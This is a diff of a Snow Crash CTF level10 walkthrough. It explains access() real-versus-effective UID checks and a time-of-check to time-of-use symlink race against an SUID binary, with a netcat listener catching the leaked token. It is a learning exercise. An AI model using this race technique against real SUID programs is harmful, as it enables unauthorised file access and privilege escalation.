@@ -42,15 +42,9 @@ printf("You don't have access to %s\n", "token"You don't have access to token
 +++ exited (status 31) +++
 ```
 
-**<<<----- not sure about the permissions part**
+We can see that `access` is checking for the **mode 4**, which is equivalent to `R_OK`(reading permissions). [[xxx]](https://man7.org/linux/man-pages/man2/access.2.html) We have the permissions for read and write as user _flag10_, but unfortunately `access` is performing the checks on the real UID (which in our case refers to _level10_) and not the effective UID (which due to the SUID bit on the executable `level10` refers to _flag10_). [[xxx]](https://man7.org/linux/man-pages/man2/access.2.html), [[yyy]](https://stackoverflow.com/questions/32455684/difference-between-real-user-id-effective-user-id-and-saved-user-id)
 
-We can see that `access` is checking for the **mode 4**, which includes `R_OK`(read), `W_OK` (write), and `X_OK` (exeucute). [[xxx]](https://man7.org/linux/man-pages/man2/access.2.html) We only have the permissions for read and write, which is equal to **mode 3**.
-
-**---->>> now hennes part**
-
-We can see that `access is checking for **mode 4**, which means we need `R_OK` (read) permissions on the file. But since we don't have any permissions on `token` we can't run the program with it.
-
-Let's create a file where we have read permissions
+Let's create a file where we have read permissions with the real user calling the process, which is user _level10_ in our case.
 
 ```shell
 echo banana > /tmp/file
@@ -73,7 +67,7 @@ printf("Unable to connect to host %s\n", "127.0.0.1"Unable to connect to host 12
 exit(1 <unfinished ...>
 +++ exited (status 1) +++
 ```
-As we can't connect to the host, we need to run something to actually connect to on `port 6969` as the `fflush`call shows us. Let's open a new TTY and run `netcat` in listen mode on 6969 there and rerun the binary. 
+As we can't connect to the host, we need to run something to actually connect to on `port 6969` as the `fflush` call shows us. Let's open a new TTY and run [netcat](https://github.com/hennneh/snow-crash/wiki/Commands-and-Tools#netcat) in listen mode on 6969 there and rerun the binary. 
 
 ```shell
 on TTY2 --->
@@ -87,7 +81,7 @@ Connecting to 127.0.0.1:6969 .. Connected!
 Sending file .. wrote file!
 ```
 
-Great, we receive the contents of the `file`! Now we only need to be able to access `token`. Using `man access` we learn about a race condition vulnerability called `time-of-check to time-of-use` as well as the fact that symbolic links are always being dereferenced. [[xxx](https://en.wikipedia.org/wiki/Time-of-check_to_time-of-use)] Let's create a script that moves a symbolic link between `file` and `token`.
+Great, we receive the contents of the `file`! Now we only need to be able to access `token`. Using `man access` we learn about a race condition vulnerability called **time-of-check to time-of-use** as well as the fact that symbolic links are always being dereferenced. [[xxx](https://en.wikipedia.org/wiki/Time-of-check_to_time-of-use)] Let's create a script that moves a symbolic link between `file` and `token`.
 
 ```shell
 while true; do
@@ -104,7 +98,7 @@ while true; do
 done
 ```
 
-Now we need to open a third TTY, where we run `netcat` and keep listening after a successful connection. 
+Now we need to open a third TTY, where we run `nc` and keep listening after a successful connection. 
 
 ```shell
 level10@SnowCrash:~$ nc -lk 6969
